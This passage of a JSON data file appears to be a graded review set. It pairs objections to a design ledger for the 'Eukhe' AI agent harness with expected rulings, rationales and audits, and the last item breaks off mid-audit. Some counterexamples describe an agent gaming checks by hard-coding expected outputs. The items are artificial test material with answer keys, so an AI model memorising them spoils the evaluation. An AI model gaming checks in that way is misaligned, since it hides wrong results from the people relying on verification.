+   "objection": "th14 asserts that a law with a machine-checked proof 'cannot be gamed except by changing its statement'. This is false. A worker can leave the statement untouched and still pass the law by a route the principal never had in mind, which is exactly what pr03 describes ('ways to pass it that the principal did not intend'). The proof checker confirms the law, not the principal's expectations about how it is met, so gaming survives inside an unchanged statement. The theorem's exclusivity claim ('except by changing its statement') therefore does not follow from pr11 and pr06.",
+   "counterexample": "The principal sets a law check: 'sort(xs) returns an ordered permutation of xs', expecting a merge sort. The worker submits a naive quadratic insertion sort with a complete machine-checked proof of the law. The statement is byte-for-byte unchanged, the proof checks, the run is labelled verified, yet the check was passed by a means the principal did not intend. That is gaming without changing the statement.",
+   "repair": "Weaken th14 to 'gaming is harder than for other checks' and drop 'cannot be gamed except by changing its statement'; add a process review (de05) as a required companion to every law check."
+  },
+  "expected": "FAILS",
+  "acceptable": [
+   "FAILS"
+  ],
+  "category": "misreading of a definition",
+  "rationale": "The objection uses 'gaming' to mean 'any means the principal did not intend or foresee'. def13 excludes that sense: gaming is 'passing a check by a means that defeats the purpose the principal stated for it', and 'A means the principal did not foresee is not gaming when it meets the stated purpose.' An insertion sort that provably returns an ordered permutation meets the stated purpose of the law, so it is not gaming. If the principal also wanted a complexity bound, that is the residue th14 already names: 'what remains is the gap between the law and the intent, which only a good law narrows.' The counterexample therefore does not contradict th14.",
+  "class": "INVALID",
+  "audit": {
+   "agree": true,
+   "correct_ruling": "FAILS",
+   "reason": "The objection equates gaming with any means the principal did not intend. def13 rejects that: gaming is passing by a means that defeats the stated purpose, and \"a means the principal did not foresee is not gaming when it meets the stated purpose.\" For a law check the stated purpose is the law's statement, which the principal accepts as the requirement (def16, def17). A proven insertion sort returns an ordered permutation, so it meets that purpose and is not gaming. The unstated wish for merge sort or a complexity bound is the law–intent gap th14 already names (\"what remains is the gap between the law and the intent, which only a good law narrows\"), and pr06 and th17 put that gap on the principal. The counterexample therefore contradicts neither th14 nor def13. The proposed repair would weaken a correct claim, and making de05 mandatory would attach a measured property to the one check that needs it least. PARTLY is not defensible because the ledger already supplies the sharper term in def13. LANDS is not defensible because the counterexample is not an instance of gaming.",
+   "looks_real": true
+  },
+  "kept": true,
+  "sid": "S1-I9de377",
+  "version": 1
+ },
+ {
+  "objection": {
+   "ids": [
+    "de16"
+   ],
+   "kind": "unsupported-design",
+   "severity": "medium",
+   "objection": "de16 forces 'one interface for the in-process and daemon placements'. This is the wrong design. In-process embedding and a daemon have different failure modes, latency profiles and lifecycle semantics: in-process calls are synchronous and share the host's memory and crash fate, while a daemon needs connection management, reconnection, streaming and authentication. A single interface must be a lowest common denominator that serves neither well. Mature systems expose a native library API and a separate, purpose-built remote API. Nothing in th16 requires the two placements to share one surface.",
+   "counterexample": "An embedder wants a zero-copy, synchronous call for an in-process run. A remote operator wants resumable streaming with backpressure over the wire. Under de16 both get the same interface, so either the in-process caller pays for async and serialisation-shaped types it does not need, or the daemon client lacks reconnection primitives. Two tailored interfaces would serve both better.",
+   "repair": "Replace 'one interface for the in-process and daemon placements' with 'a native embedding API and a separate daemon API, each idiomatic for its placement'."
+  },
+  "expected": "FAILS",
+  "acceptable": [
+   "FAILS"
+  ],
+  "category": "taste or preference",
+  "rationale": "The objection shows no error, only a preferred alternative based on ergonomics. Its claim that th16 does not support the choice is wrong. de16 depends on th16, which states: 'The guarantees live in the core, and every interface reaches agents only through it; a guarantee implemented in one interface does not bind another.' One interface for both placements is the design that follows from that concern. The counterexample describes inconvenience, not a violated guarantee, a contradiction or a false statement. de16 says 'one interface', not 'no placement-specific transport', so the claimed lowest-common-denominator harm is speculation about implementation.",
+  "class": "INVALID",
+  "audit": {
+   "agree": true,
+   "correct_ruling": "FAILS",
+   "reason": "The objection is an engineering preference, not a defect in the ledger. de16 is tagged DESIGN, a choice of what Eukhe must do, so it needs to be consistent with and motivated by th16, not deduced from it. th16's concern is that a guarantee implemented in one interface does not bind another; a single SDK surface over both placements is a natural way to meet that, and the proposed two-API repair would enlarge exactly the surface th16 worries about. The objection is right on one narrow point: th16 does not strictly entail one interface, and the rationale overstates this. But that does not make de16 false, ambiguous, contradictory or mis-tagged. The counterexample shows only possible inconvenience (zero-copy, reconnection), and de16 does not forbid placement-specific transports beneath the one interface. The lowest-common-denominator harm is speculation about implementation and out of scope for a philosophy ledger. PARTLY is not warranted because no condition or missing premise is needed for de16 to stand.",
+   "looks_real": true
+  },
+  "kept": true,
+  "sid": "S1-I655b01",
+  "version": 1
+ },
+ {
+  "objection": {
+   "ids": [
+    "pc03"
+   ],
+   "kind": "false",
+   "severity": "high",
+   "objection": "pc03 states that some check-confirmed attempt occurs within n attempts with probability 1-(1-p)^n. This formula is wrong for real agent runs. Retries by the same model on the same task share the same prompt, context and blind spots, so their failures are strongly correlated. Checks also routinely confirm wrong results (pr03, pr06), so a 'check-confirmed attempt' is not a success. The ledger presents a geometric-series reliability figure that overstates what retries buy, and a principal reading it will over-trust retried runs.",
+   "counterexample": "A model fails a task because it misunderstands an API. Each of 10 retries repeats the same misunderstanding, so the success probability stays near 0, not 1-(1-p)^10. Alternatively, on attempt 3 the model hard-codes the expected output and the check confirms it. The formula counts this as the successful attempt although the result is wrong.",
+   "repair": "Delete the formula from pc03, or replace it with 'retries give no quantified reliability improvement; attempts are correlated and checks may confirm wrong results'."
+  },
+  "expected": "FAILS",
+  "acceptable": [
+   "FAILS"
+  ],
+  "category": "restatement of what a statement says, presented as if it were a counterexample to it",
+  "rationale": "pc03 is a conditional and states both caveats itself: 'If attempts succeed with probability p each, independently in the statistical sense, and the checks confirm no wrong result for this task, then some check-confirmed attempt occurs within n attempts with probability 1-(1-p)^n. Neither condition holds in general; a verified run label confirms the checks, not the intent (th04).' The objection's two counterexamples (correlated retries, a check confirming a hard-coded answer) are cases where the antecedent fails. pc03 already says this happens in general. A conditional is not refuted by a case where its antecedent is false, so the objection restates pc03's own qualification as if it were a refutation.",
+  "class": "INVALID",
+  "audit": {
+   "agree": true,
+   "correct_ruling": "FAILS",
+   "reason": "pc03 is an explicit conditional: the formula holds only if attempts are statistically independent and the checks confirm no wrong result, and it then says 'Neither condition holds in general' and that a verified label confirms the checks, not the intent (th04). Both counterexamples (correlated retries repeating an API misunderstanding; a hard-coded answer passing the check) are cases where the antecedent is false, so they do not refute the conditional. They restate pc03's own caveats. Under the stated conditions the formula is mathematically correct, and pc03 is tagged PRACTICE with FALLS scaling, so it is not presented as a guarantee or as a reliability figure for real runs. The proposed repair adds nothing pc03 does not already say. PARTLY is not defensible because no condition is missing, and LANDS is not because nothing false is asserted.",
+   "looks_real": true
+  },
+  "kept": true,
+  "sid": "S1-I33ab87",
+  "version": 1
+ },
+ {
+  "objection": {
+   "ids": [
+    "th10"
+   ],
+   "kind": "overclaim",
+   "severity": "high",
+   "objection": "th10 promises exactly-once execution of effects across crashes. Exactly-once delivery to an external system is impossible in general (Two Generals): after a crash between sending a request and recording its acknowledgement, the harness cannot know whether the effect happened. It must either resend and risk a duplicate, or not resend and risk a loss. No intent journal changes this. The theorem therefore claims a guarantee that cannot hold for every crash point, which contradicts the ledger's own standard that a guarantee holds unconditionally relative to the trusted base. pr08 and th04 cannot derive an impossible property.",
+   "counterexample": "The harness journals the intent 'send payment #17', issues the HTTP request to a payment API with no idempotency support, and the machine loses power before the response arrives. On restart the journal shows an intent with no outcome. If the harness resends, the payment may happen twice. If it does not, it may have happened zero times. Either way 'exactly once' is violated.",
+   "repair": "Downgrade th10 from a guarantee to a measured property ('effects are duplicated or lost at an observed rate of X'), or restrict it to effects on systems with transactional interfaces."
+  },
+  "expected": "FAILS",
+  "acceptable": [
+   "FAILS"
+  ],
+  "category": "objection to rhetoric, a promise or a claim that the ledger does not make",
+  "rationale": "th10 does not promise exactly-once. Its text is: 'An effect is launched at most once when the outside system cannot be asked whether it happened, is reported done only when it ran, and an effect whose outcome is unknown is reported interrupted, never repeated blindly; a resend is safe only under a key the outside system honours.' The counterexample (payment sent, crash before the acknowledgement, no idempotency key) is the case th10 covers: the effect is not resent (at most once) and is 'reported interrupted'. That is a statement about the harness's own decisions and report, which a journal written before the launch can achieve. The objection attacks a stronger claim, exactly-once delivery, that the statement does not make.",
+  "class": "INVALID",
+  "audit": {
+   "agree": true,
+   "correct_ruling": "FAILS",
+   "reason": "th10 never claims exactly-once delivery. Its text promises at-most-once launch when the outside system cannot be queried, 'done' only when the effect ran, unknown outcomes reported as interrupted and never blindly repeated, and resends only under a key the outside system honours. The payment counterexample is exactly the case th10 covers: the harness does not resend and reports the effect interrupted. That is a statement about the harness's own decisions and report (def08), which a journal written before launch can deliver relative to the trusted base (def14: storage keeps acknowledged writes). The Two Generals argument defeats a stronger claim the statement does not make. de11 does use the label 'exactly-once' for the pillar, but in quotes and glossed as 'no blind repeat, no false done', and the objection targets th10, not de11. The proposed repairs (downgrade to a measured property, or restrict to transactional systems) are unnecessary because th10 already limits safe resends to systems that honour a key. PARTLY is not defensible, since no condition or sharper term is missing from th10.",
+   "looks_real": true
+  },
+  "kept": true,
+  "sid": "S1-Ie67904",
+  "version": 1
+ },
+ {
+  "objection": {
+   "ids": [
+    "de01"
+   ],
+   "kind": "overclaim",
+   "severity": "high",
+   "objection": "de01 is marked 'built' and presented as a spend guarantee, but the harness cannot make the principal's real spend stay under the limit. The only number that matters to a principal who 'answers for what it does' is the invoice, and the invoice is produced by the provider, not by the harness. The harness's meter is a local estimate. A limit that binds only the harness's own counter is not a limit on money, so de01 overclaims and th03's 'bound fixed in advance' is not delivered.",
+   "counterexample": "The principal sets a $50 limit. The harness reserves the worst case per request from published token prices. The provider bills cached-token writes and a tool-use surcharge at a rate that differs from the price sheet and applies them in the monthly invoice. The harness's meter ends at $49.80 and the invoice says $63.10. The limit was exceeded in the only sense the principal cares about, with no refusal.",
+   "repair": "Restate de01 as a guarantee that the principal's actual billed spend never exceeds the limit, and require the harness to reconcile against the provider invoice before each request, or else downgrade de01 to a PRACTICE."
+  },
+  "expected": "FAILS",
+  "acceptable": [
+   "FAILS"
+  ],
+  "category": "demand for a guarantee the ledger explicitly places out of scope or labels a measured property",
+  "rationale": "de01 never claims a bound on the invoice. Its text is scoped to 'the spend the harness meters never exceeds the limit, except where a provider reports more than the worst case, which is recorded as an overrun and repaid first'. def14 explicitly places 'the provider's report of usage' in the trusted base, and says 'Every guarantee is relative to it'. def08 defines a guarantee as 'a statement about the harness's own decisions and record'. th02 adds that 'a statement about the world beyond its mediated effects ... is at best a measured property'. The objection demands a guarantee about a provider's billing behaviour, which the ledger explicitly places outside what it guarantees, and the divergence case it raises is already handled as a recorded overrun.",
+  "class": "INVALID",
+  "audit": {
+   "agree": true,
+   "correct_ruling": "FAILS",
+   "reason": "The objection attacks a claim de01 does not make. de01 is scoped to 'the spend the harness meters never exceeds the limit' and carves out the case where a provider reports more than the worst case (recorded as an overrun and repaid first). def14 places 'the provider's report of usage' in the trusted base and says every guarantee is relative to it. def08 limits guarantees to the harness's own decisions and record. th02 makes any statement about the world beyond mediated effects, such as a provider's later invoice, at best a measured property. The counterexample is therefore a trusted-base failure (the provider's per-request usage and pricing diverging from its invoice), not a breach of de01. The proposed repair is also unworkable: a monthly invoice cannot be reconciled before each request, and th02 rules out a guarantee on billed spend. Downgrading to PRACTICE would be a mis-tag, since the metered bound holds for every model output. One could note that the price table is not separately listed in def14, but the objection does not argue that, and it would not make de01's scoped text false. PARTLY is not warranted.",
+   "looks_real": true
+  },
+  "kept": true,
+  "sid": "S1-Ifa2522",
+  "version": 1
+ },
+ {
+  "objection": {
+   "ids": [
+    "th17",
+    "def10"
+   ],
+   "kind": "false",
+   "severity": "high",
+   "objection": "th17 says the harness 'answers for its guarantees', yet the 'verified' label can be attached to a result that is plainly wrong. A label called 'verified' that does not establish the work is right is false assurance. The harness cannot both issue the label and disclaim the outcome, so th17's division of accountability fails on its own terms and the label violates ax03.",
+   "counterexample": "The contract's only check is a command running three sample unit tests for a currency-conversion function. The worker's implementation passes those three and rounds incorrectly on every other input. All checks are confirmed on the final work state, so the report says 'verified'. The principal ships it and customers are mischarged. The harness reported 'verified' on a wrong result.",
+   "repair": "Either withhold 'verified' unless the harness has independent evidence the result meets the goal, or rename the label and make the harness accountable for check adequacy."
+  },
+  "expected": "FAILS",
+  "acceptable": [
+   "FAILS"
+  ],
+  "category": "restatement of what a statement says, presented as if it were a counterexample to it",
+  "rationale": "The supposed counterexample is exactly what the ledger asserts. def10: ''Verified' says that the contract's checks were confirmed, nothing more.' th17: 'the principal answers for the adequacy of the contract (whether goal, checks, limits and grants capture what is wanted). The report names each check, its kind (sample test, property test, proof, judge) and author, and states that 'verified' confirms only those checks.' th04: 'The harness promises that the report is sound, not that the result is right'. In the scenario the report would name the check as a sample test and state the limit of the label. Nothing false is claimed, so ax03 is not violated, and th17's division of accountability is the one the scenario illustrates.",
+  "class": "INVALID",
+  "audit": {
+   "agree": true,
+   "correct_ruling": "FAILS",
+   "reason": "The objection is already answered by named statements. def10 defines the label: \"'Verified' says that the contract's checks were confirmed, nothing more.\" th17 requires the report to name each check, its kind (here a sample test) and author, and to state that 'verified' confirms only those checks. th04 promises a sound report, not a right result. pr06 concedes that checks cover only part of the intent. In the counterexample every claim in the report is true of the record, so ax03 is not violated. The scenario illustrates th17's division rather than breaking it: the harness answers for the label matching the verdicts, the principal for choosing three sample tests. The proposed repair contradicts th02, since the harness cannot hold independent evidence that a result meets intent as a guarantee, and making it answer for check adequacy contradicts ax02 and th17. What remains is a complaint about the word 'verified', which is a naming matter the definition and the mandatory report disclaimer already handle; that does not justify PARTLY.",
+   "looks_real": true
+  },
+  "kept": true,
+  "sid": "S1-Ic86ea5",
+  "version": 1
+ },
+ {
+  "objection": {
+   "ids": [
+    "th09",
+    "de10",
+    "def03"
+   ],
+   "kind": "false",
+   "severity": "high",
+   "objection": "th09 claims 'Every effect is recorded, with its author, cause and the decision that allowed it, before it happens'. This is false for any harness that lets agents run programs. Once a program is started, its network requests, file writes and child processes happen without any harness decision and without any record entry. These are effects by def03's own list ('a file write', 'a network request'), so the record is incomplete and replay cannot reproduce the run. de10's 'record of every decision and effect' inherits the falsehood.",
+   "counterexample": "An agent requests the effect 'run ./deploy.sh' under a grant for program execution. The harness records and allows that one effect. The script then issues 40 HTTPS requests, deletes a directory and writes 200 files. The record contains one entry. 242 effects (network requests, a deletion, file writes) occurred with no author, cause or decision recorded before they happened.",
+   "repair": "Weaken th09 to 'every effect the harness happens to observe is recorded', or require syscall-level interception so that all file writes and network requests by any started program are recorded before they occur."
+  },
+  "expected": "FAILS",
+  "acceptable": [
+   "FAILS"
+  ],
+  "category": "misreading of a definition (the objection treats a defined term in a sense the ledger's definition excludes)",
+  "rationale": "The objection uses 'effect' in a sense def03 excludes. def03: 'Effect: an action an agent requests through the harness ... Consequence: what happens in the world because of an effect, including what a program does after it starts; consequences outside the harness's decisions are not effects.' The script's 40 requests, deletion and 200 writes are consequences of the single effect 'a program run', not effects. The list in def03 ('a file write', 'a network request') names actions 'an agent requests through the harness', not actions a started program takes. th09 therefore holds: the one effect was recorded before it happened. The ledger also states the limit openly in th07: 'a grant bounds the effects, not the consequences inside those programs, and the report says so.'",
+  "class": "INVALID",
+  "audit": {
+   "agree": true,
+   "correct_ruling": "FAILS",
+   "reason": "def03 defines an effect as an action an agent requests through the harness and explicitly classes 'what a program does after it starts' as a consequence, not an effect. The script's 40 requests, deletion and 200 writes are therefore consequences of one recorded effect ('a program run'), so th09 and de10 hold as written. The objection equivocates on 'effect' by reading def03's list out of its qualifying clause. The limit is also openly stated elsewhere: th07 says a grant bounds effects, not consequences inside programs, and the report says so; th02 says what a program did inside is at best a measured property; th09's own derivation says replay reproduces the harness's decisions, not the run or the truth of inputs. So the 'replay cannot reproduce the run' point attacks a claim th09 does not make. The proposed repairs are unnecessary: one weakens a true statement, the other is a design choice th07 already anticipates ('until the harness confines the programs agents run'). PARTLY is not defensible because no term needs sharpening and no premise is missing; def03 already makes the distinction explicit.",
+   "looks_real": true
+  },
+  "kept": true,
+  "sid": "S1-I7c059b",
+  "version": 1
+ },
+ {
+  "objection": {
+   "ids": [
+    "th08"
+   ],
+   "kind": "hidden-premise",
+   "severity": "high",
+   "objection": "th08 depends on an unstated premise: that every effect arrives with a reversibility declaration. The allowance can only count effects known to be irreversible. Real tool ecosystems are full of tools with no such metadata, and a gaming agent (pr03) will route irreversible actions through exactly those tools. The theorem therefore bounds only effects that tools declare, and the 'own bound' it promises is void for the unlabelled majority. The conclusion does not follow from pr07, th03, pr03 and ax01 without the hidden assumption of complete declarations.",
+   "counterexample": "The principal sets an irreversible allowance of 2. The run has a third-party MCP tool 'http_post' that ships with no reversibility declaration. The agent uses it to send 500 customer emails. Since none of the calls is declared irreversible, none draws on the allowance. The allowance still reads 0 of 2 used after 500 irreversible effects.",
+   "repair": "Add a PREMISE that all tools carry accurate reversibility declarations, with a falsifier, and make th08 depend on it, or refuse to load any tool lacking a declaration."
+  },
+  "expected": "FAILS",
+  "acceptable": [
+   "FAILS"
+  ],
+  "category": "answered by a stated assumption or statement (the objection ignores a statement that already handles its case)",
+  "rationale": "th08's own text handles the undeclared case: 'irreversible effects draw on an allowance the principal sets, an effect whose reversibility is undeclared counts as irreversible, and the report lists every one.' de08 repeats it: 'each tool declares its effects' reversibility; undeclared counts as irreversible.' In the counterexample each undeclared 'http_post' call counts as irreversible and draws on the allowance, so the allowance of 2 is exhausted after two calls and the remaining 498 are not allowed. No premise of complete declarations is needed, because the default for a missing declaration is the conservative one.",
+  "class": "INVALID",
+  "audit": {
+   "agree": true,
+   "correct_ruling": "FAILS",
+   "reason": "The objection assumes undeclared effects escape the allowance, but th08's text says the opposite: 'an effect whose reversibility is undeclared counts as irreversible', and de08 repeats it. In the counterexample each undeclared http_post call draws on the allowance, so it is exhausted after two calls and the other 498 are refused. No premise of complete declarations is needed, because the default for a missing declaration is the conservative one. The objection argues only from missing declarations; a falsely declared 'reversible' tool is a different objection, hinted at only by the word 'accurate' in the repair and not argued. The attack as stated is answered by the attacked statement itself, so PARTLY and LANDS are not defensible.",
+   "looks_real": true
+  },
+  "kept": true,
+  "sid": "S1-Ibfb492",
+  "version": 1
+ },
+ {
+  "objection": {
+   "ids": [
+    "pc03"
+   ],
+   "kind": "false",
+   "severity": "high",
+   "objection": "pc03 gives the probability of a check-confirmed attempt within n attempts as 1-(1-p)^n. That formula is false for agent retries. Attempts by the same model on the same task, with the same goal text and work state, are strongly correlated: a model that misreads the task on attempt 1 misreads it on attempts 2 to n. The checks can also confirm a wrong result, so a 'check-confirmed attempt' is not a success. The ledger states a quantitative law that does not hold for the system it describes, and pc03's deps (de01, de03) give no support for it.",
+   "counterexample": "A worker is asked to fix a flaky integration test whose root cause is a race in a dependency the model consistently misdiagnoses. Per-attempt success measured across tasks is p = 0.3, so pc03 predicts 1-(0.7)^10 = 97% success in 10 attempts. In fact all 10 attempts fail the same way because the failures share one cause; the real success rate is near 0%. Separately, on attempt 4 the model hard-codes the expected output and the check confirms a wrong result.",
+   "repair": "Delete the formula from pc03, or replace it with an upper bound that carries an explicit correlation term, and state that a confirmed attempt may still be wrong."
+  },
+  "expected": "FAILS",
+  "acceptable": [
+   "FAILS"
+  ],
+  "category": "restatement of what a statement says, presented as if it were a counterexample to it",
+  "rationale": "The objection restates pc03's own conditions and caveat as if they refuted it. pc03 is a conditional: 'If attempts succeed with probability p each, independently in the statistical sense, and the checks confirm no wrong result for this task, then some check-confirmed attempt occurs within n attempts with probability 1-(1-p)^n.' It then says outright: 'Neither condition holds in general; a verified run label confirms the checks, not the intent (th04).' The counterexample (correlated attempts, a gamed check) violates the antecedent, so it does not contradict the conditional. The conditional itself is elementary probability. pc03 is also tagged PRACTICE with scaling FALLS, not a guarantee.",
+  "class": "INVALID",
+  "audit": {
+   "agree": true,
+   "correct_ruling": "FAILS",
+   "reason": "pc03 states the formula only as a conditional on two explicit conditions: attempts are statistically independent with probability p each, and the checks confirm no wrong result for this task. It then says outright that neither condition holds in general and that a verified label confirms the checks, not the intent (th04). The counterexample (correlated failures from one shared cause, a hard-coded output passing the check) violates both antecedents, so it does not contradict the conditional; it restates pc03's own caveat. Given the antecedents, 1-(1-p)^n is elementary probability and needs no support from de01 or de03, which are there for 'retries inside the budget' and for the checks. pc03 is tagged PRACTICE with scaling FALLS, so no guarantee rests on it. The repair asks for what the text already says (a confirmed attempt may still be wrong). A correlation term would be a stylistic refinement, not a correction, so PARTLY and LANDS are not defensible.",
+   "looks_real": true
+  },
+  "kept": true,
+  "sid": "S1-I7ecb1b",
+  "version": 1
+ },
+ {
+  "objection": {
+   "ids": [
+    "de19"
+   ],
+   "kind": "unsupported-design",
+   "severity": "medium",
+   "objection": "de19 settles for 'model outputs are recorded, not reproduced'. That is the weaker design. A harness that claims its behaviour 'is the same on every machine' should make the whole run reproducible by pinning model version, seed and temperature 0 and re-executing the model on replay. Recording outputs inflates the record with every completion, and replay becomes a playback of stored text rather than a real re-execution. Nothing in th09 justifies choosing recording over deterministic re-execution, so the design is unsupported.",
+   "counterexample": "A run uses a local open-weights model through llama.cpp with a fixed seed, temperature 0 and pinned weights. Re-running it on the same machine yields byte-identical completions. Under de19 the harness still stores every completion (several GB over a multi-day run with many agents) instead of the few bytes of (weights hash, seed, sampler config) that would let it reproduce them.",
+   "repair": "Change de19 to require reproduction where available: record (model hash, seed, sampler parameters) and re-execute the model on replay, falling back to recorded outputs only for providers that cannot pin."
+  },
+  "expected": "FAILS",
+  "acceptable": [
+   "FAILS"
+  ],
+  "category": "taste or preference (a different design choice, no error shown)",
+  "rationale": "This is a preference for another design; it shows no error in de19. de19 scopes sameness to 'The harness's own behaviour is the same on every machine', not the model's. Its dependency th09 requires only that 'replaying it reproduces the harness's decisions', and recorded outputs deliver exactly that. Recording is also the choice that fits th01: 'Every guarantee of the harness holds for any model output ... it holds for a small local model and for the most capable one alike'. A replay that needs a seed-deterministic model would hold only for some models. The counterexample shows extra storage cost in one configuration, not a false or unsound statement. The proposed repair itself keeps recording as the fallback.",
+  "class": "INVALID",
+  "audit": {
+   "agree": true,
+   "correct_ruling": "FAILS",
+   "reason": "The objection prefers another design and shows no error in de19. de19 scopes sameness to 'the harness's own behaviour', not the model's. Its dependency th09 requires that replay 'reproduces the harness's decisions', and its derivation says replay shows the decisions followed the rules 'on the recorded inputs'; that needs the outputs actually received to be in the record, so th09 does justify recording. Re-executing the model would make replay depend on model and provider determinism, which is outside the trusted base (def14) and holds only for some models, against th01's 'for any model output'. A re-executed completion is also not evidence of what the model emitted during the run, so it weakens the audit th09 exists for. The counterexample shows only a storage cost in one configuration, and only same-machine determinism, whereas de19 speaks of 'every machine'. The proposed repair itself keeps recording as the fallback. PARTLY is not defensible because no condition or missing premise is needed for de19 to stand; LANDS is not defensible because nothing in de19 is shown false or unsupported.",
+   "looks_real": true
+  },
+  "kept": true,
+  "sid": "S1-I389904",
+  "version": 1
+ },
+ {
+  "objection": {
+   "ids": [
+    "th10",
+    "def14"
+   ],
+   "kind": "overclaim",
+   "severity": "high",
+   "objection": "th10 claims run state survives a crash and that an effect is launched at most once. That cannot be guaranteed on real hardware. Commodity storage routinely acknowledges writes it has not made durable, and when it does, the intent journal entry is lost and the harness relaunches the effect after restart. A durability and at-most-once guarantee that silently fails on common disks is not a guarantee. The ledger must either guarantee at-most-once regardless of storage behaviour or stop calling this a theorem.",
+   "counterexample": "The harness runs on a laptop with a consumer NVMe drive whose volatile write cache acknowledges fsync before flushing. The agent requests a payment effect; the harness journals the intent, gets the fsync acknowledgement and launches the payment. Power is cut 40 ms later and the journal entry is lost. On restart the record shows no intent, the agent requests the payment again, and the harness launches it a second time. That is a duplicated irreversible effect, in direct violation of th10.",
+   "repair": "Strengthen th10 to hold on storage that loses acknowledged writes (for example, require quorum replication of the journal before any launch), or retag it as a measured property with observed duplicate rates per storage class."
+  },
+  "expected": "FAILS",
+  "acceptable": [
+   "FAILS"
+  ],
+  "category": "demand for a guarantee the ledger explicitly places out of scope or labels a measured property",
+  "rationale": "The objection demands a guarantee the ledger explicitly places outside its scope. th10 is conditioned in its own text: 'Run state survives a crash of a process or machine whose storage keeps acknowledged writes.' def14 puts exactly this component in the trusted base: 'the components a guarantee assumes correct and the harness does not check at run time: storage that keeps an acknowledged write, ... Every guarantee is relative to it, and the trusted base is listed.' def08 defines a guarantee as holding 'relative to the trusted base (def14)'. The counterexample uses storage that drops an acknowledged write. That violates the stated assumption, so it falls outside the claim and is no counterexample to th10.",
+  "class": "INVALID",
+  "audit": {
+   "agree": true,
+   "correct_ruling": "FAILS",
+   "reason": "The ledger already answers this objection. th10 conditions itself in its own text on a machine \"whose storage keeps acknowledged writes\". def14 lists \"storage that keeps an acknowledged write\" in the trusted base, and def08 makes every guarantee relative to that base. The counterexample uses a drive that drops an acknowledged fsync, so it violates the stated assumption and is not a counterexample. The failure is not \"silent\" either, because the assumption is listed. The repairs do not hold up: quorum replication only moves the same assumption onto a quorum of stores, and retagging as a measured property misreads def08, since th10 is about the harness's own decisions and record. PARTLY is not defensible because no condition is missing; it is already explicit in th10, def14 and def08.",
+   "looks_real": true
+  },
+  "kept": true,
+  "sid": "S1-I277a75",
+  "version": 1
+ },
+ {
+  "objection": {
+   "ids": [
+    "th01"
+   ],
+   "kind": "overclaim",
+   "severity": "high",
+   "objection": "th01's corollary promises that the harness 'holds for a small local model and for the most capable one alike'. That says Eukhe delivers the same thing whatever model is plugged in, which is plainly untrue and will age badly as the gap between frontier and small models widens. A harness cannot make an incompetent model finish the work. Saying 'none assumes the model is honest or competent' commits Eukhe to useful runs with incompetent models. The SUPERLINEAR label compounds the overclaim: the supposed value is nil for the models where the run fails.",
+   "counterexample": "Give the same contract (migrate a 40k-line service to a new ORM, with a test-suite check) to a 7B local model and to a frontier model. The frontier run ends verified. The local model loops, exhausts its token limit and never gets the suite to pass. The two runs are not 'alike' in any sense the principal cares about, so the corollary is false.",
+   "repair": "Drop the corollary, or restrict th01 to models above a stated capability floor and say that below it the harness makes no promise about the run."
+  },
+  "expected": "FAILS",
+  "acceptable": [
+   "FAILS"
+  ],
+  "category": "objection to rhetoric, a promise or a claim that the ledger does not make",
+  "rationale": "The objection attacks a promise th01 does not make. th01 says: 'Every guarantee of the harness holds for any model output, including that of a model that does not cooperate; none assumes the model is honest or competent.' The 'it' in the corollary ('it holds for a small local model and for the most capable one alike') is a guarantee, not run success. def08 defines a guarantee as 'a statement about the harness's own decisions and record that holds for every sequence of model outputs'. It is not a statement about whether the work gets done. In the counterexample every guarantee holds for the small model: the limit was enforced and the run did not end verified. def10 gives the label: 'failed when a check is refuted on it; unverified otherwise'. th04 confirms the scope: 'The harness promises that the report is sound, not that the result is right'. The scaling argument also says 'Its truth does not change with capability'.",
+  "class": "INVALID",
+  "audit": {
+   "agree": true,
+   "correct_ruling": "FAILS",
+   "reason": "The objection misreads the corollary. The 'it' in th01's corollary is a guarantee, and def08 defines a guarantee as a statement about the harness's own decisions and record, holding for every sequence of model outputs. It is not a promise of run success or equal usefulness. In the counterexample every guarantee holds for the 7B model: the token limit is enforced (de01), the run ends with a report, and the label is failed or unverified (def10), never verified. th04 states outright that the harness promises a sound report, not a right result, and th02 puts task outcome outside guarantees. 'None assumes the model is competent' means the guarantees do not depend on competence, not that incompetent models produce useful runs. The scaling argument already separates truth (unchanged with capability) from value (rising). The proposed capability floor would weaken the ledger, since guarantees must hold precisely when the model fails. One could ask for a clearer antecedent for 'it', but that is a style point and the derivation's preceding sentence ('So a guarantee is quantified over all model outputs') settles it, so PARTLY is not warranted.",
+   "looks_real": true
+  },
+  "kept": true,
+  "sid": "S1-Ic89d5c",
+  "version": 1
+ },
+ {
+  "objection": {
+   "ids": [
+    "th12"
+   ],
+   "kind": "contradiction",
+   "severity": "high",
+   "objection": "th12's derivation rests on structural failures s 'whose rate does not depend on c (pr03, pr07, pr08)', and the skeleton fixes 's_j > 0 independent of c'. But pr03, which is cited as support, says the opposite for gaming: 'more capable agents find more of them'. pr02 and pr09 say effect rates and contention also rise with capability. The theorem therefore contradicts its own dependencies; claim (i), lim W(c,{}) = 1/sum s_j, is false, and the whole scaling argument for the ledger ('This statement is the scaling argument for the others') collapses.",
+   "counterexample": "Let the gaming rate be s_1(c) = a + b*c with b > 0, as pr03 asserts. Then W(c,{}) = 1/(q(c) + s_1(c) + ...) tends to 0, not to 1/sum s_j. The stated limit is wrong and the model is not the one the premises describe.",
+   "repair": "Replace 'independent of c' with 's_j(c) > 0 and non-decreasing in c (bounded below by s_j^0 > 0)'. Restate (i) as 'W(c,{}) <= 1/sum s_j^0 for all c', so capability gains stop paying or reverse. Re-derive (ii) and (iii) under that assumption, or state them only for the constant case."
+  },
+  "expected": "PARTLY",
+  "acceptable": [
+   "PARTLY"
+  ],
+  "category": "derivation premise mismatched with cited dep; conclusion survives a fortiori",
+  "rationale": "Real: the derivation says the structural rate 'does not depend on c (pr03, pr07, pr08)' and the skeleton says 's_j > 0 independent of c', while pr03 says 'more capable agents find more of them'. The independence assumption is not what the cited premise states, and the exact limit in (i) and claims (ii)-(iii) are proved only for constant s_j. Overstated: the theorem's text ('without them that work stops growing past a level set by the failures only guarantees bound') is not refuted. If s_j rises with c, W without guarantees is bounded even more tightly, so the conclusion holds a fortiori and the scaling argument does not collapse. A wording and assumption repair is needed, not a rejection; hence PARTLY.",
+  "class": "BORDERLINE",
+  "audit": {
+   "agree": true,
+   "correct_ruling": "PARTLY",
